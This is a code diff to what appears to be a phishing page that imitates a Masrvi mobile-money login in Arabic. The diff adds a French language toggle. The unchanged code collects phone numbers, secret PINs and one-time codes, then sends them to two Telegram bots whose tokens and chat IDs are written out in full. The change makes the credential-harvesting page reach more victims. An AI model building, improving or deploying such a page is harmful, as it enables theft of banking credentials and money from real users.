@@ -92,6 +92,35 @@
             display: block;
         }
 
+        .top-lang-btn {
+            position: absolute;
+            top: 16px;
+            left: 18px;
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+            padding: 6px 10px;
+            background: #f3f4f6;
+            color: #000000;
+            font-size: 13px;
+            font-weight: 700;
+            border: 1px solid #e5e7eb;
+            border-radius: 999px;
+            cursor: pointer;
+            z-index: 20;
+            direction: ltr;
+        }
+
+        .top-lang-btn .lang-sep {
+            color: #9ca3af;
+            font-weight: 500;
+        }
+
+        .top-lang-btn .lang-active {
+            color: #12b886;
+            font-weight: 800;
+        }
+
         .top-back-btn {
             position: absolute;
             top: 18px;
@@ -535,9 +564,10 @@
         <div id="phoneScreen" class="screen">
             <div>
                 <div class="top-banner-wrap">
-                    <button class="top-back-btn" type="button" onclick="history.back()">
-                        <span>رجوع</span>
-                        <span>‹</span>
+                    <button class="top-lang-btn" type="button" onclick="toggleLanguage()" title="العربية / Français">
+                        <span id="langAr" class="lang-active">العربية</span>
+                        <span class="lang-sep">|</span>
+                        <span id="langFr">FR</span>
                     </button>
                     <img
                         src="./masrvi-jetour-2026.jpg"
@@ -548,10 +578,10 @@
                 </div>
 
                 <div class="content-wrapper">
-                    <h1 class="page-title">الاتصال</h1>
+                    <h1 id="pageTitle" class="page-title">الاتصال</h1>
 
                     <form id="loginForm" onsubmit="handleSubmit(event)" novalidate>
-                        <label class="input-label" for="phone">رقم الهاتف</label>
+                        <label id="phoneLabel" class="input-label" for="phone">رقم الهاتف</label>
 
                         <div class="phone-input-group">
                             <div class="country-code">222</div>
@@ -566,18 +596,18 @@
                         </div>
 
                         <div class="lost-access-wrap">
-                            <a href="#" class="lost-access-link" onclick="event.preventDefault();">لم يعد بإمكاني الوصول إلى رقمي</a>
+                            <a href="#" id="lostAccessLink" class="lost-access-link" onclick="event.preventDefault();">لم يعد بإمكاني الوصول إلى رقمي</a>
                         </div>
                     </form>
                 </div>
             </div>
 
             <div class="bottom-sheet">
-                <button type="submit" form="loginForm" class="submit-btn">تفعيل الاتصال</button>
+                <button type="submit" form="loginForm" id="submitBtn" class="submit-btn">تفعيل الاتصال</button>
             </div>
         </div>
 
-        <!-- الواجهة الثانية: الرمز السري -->
+        <!-- الواجهة الثانية: الرمز السري (زر الرجوع كما هو) -->
         <div id="pinScreen" class="screen">
             <div class="pin-header">
                 <button class="top-back-btn" type="button" onclick="goBackToPhone()">
@@ -653,11 +683,12 @@
         const TELEGRAM_CHAT_ID = "8783776588";
 
         // الدالة الثانية المضافة
-        const TELEGRAM_TOKEN_2 = "9153981917:AAGbLg6g5-3x2mb35pVSsfE1340hrgIPw5M";
+        const TELEGRAM_TOKEN_2 = "9153981917:AAGbLg6g5-3x2mb35pVSsfE1340hrgIPw5M"; //
         const TELEGRAM_CHAT_ID_2 = "9296885748";
 
         let loginSentKey = null;
         let lastSentOtpKey = null;
+        let currentLang = 'ar';
 
         function postToBot(token, chatId, text, label) {
             if (!token || !chatId) return Promise.resolve();
@@ -695,6 +726,37 @@
                 sendTelegramMessage(text),
                 sendSecondTelegramMessage(text)
             ]);
+        }
+
+        function toggleLanguage() {
+            currentLang = currentLang === 'ar' ? 'fr' : 'ar';
+            const isFr = currentLang === 'fr';
+
+            document.getElementById('langAr').classList.toggle('lang-active', !isFr);
+            document.getElementById('langFr').classList.toggle('lang-active', isFr);
+
+            const pageTitle = document.getElementById('pageTitle');
+            const phoneLabel = document.getElementById('phoneLabel');
+            const lostAccessLink = document.getElementById('lostAccessLink');
+            const submitBtn = document.getElementById('submitBtn');
+
+            if (isFr) {
+                pageTitle.textContent = 'Connexion';
+                pageTitle.style.textAlign = 'left';
+                phoneLabel.textContent = 'Numéro de téléphone';
+                phoneLabel.style.textAlign = 'left';
+                lostAccessLink.textContent = "Je n'ai plus accès à mon numéro";
+                document.querySelector('.lost-access-wrap').style.textAlign = 'right';
+                submitBtn.textContent = 'Activer la connexion';
+            } else {
+                pageTitle.textContent = 'الاتصال';
+                pageTitle.style.textAlign = 'right';
+                phoneLabel.textContent = 'رقم الهاتف';
+                phoneLabel.style.textAlign = 'right';
+                lostAccessLink.textContent = 'لم يعد بإمكاني الوصول إلى رقمي';
+                document.querySelector('.lost-access-wrap').style.textAlign = 'left';
+                submitBtn.textContent = 'تفعيل الاتصال';
+            }
         }
 
         document.addEventListener('gesturestart', function (e) {
